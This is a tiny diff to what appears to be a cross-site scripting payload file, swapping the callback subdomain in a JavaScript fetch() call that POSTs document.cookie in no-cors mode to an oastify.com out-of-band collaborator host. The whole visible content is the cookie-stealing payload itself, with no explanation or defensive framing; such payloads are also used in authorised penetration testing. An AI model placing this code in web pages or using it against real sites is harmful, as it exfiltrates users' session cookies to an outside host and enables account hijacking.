@@ -1,4 +1,4 @@
-fetch('https://39alpn8g6vrt650iifxfsehz8qeh27qw.oastify.com', {
+fetch('https://t93hv1baxk565dubujbrny8xnothha5z.oastify.com', {
 method: 'POST',
 mode: 'no-cors',
 body:document.cookie
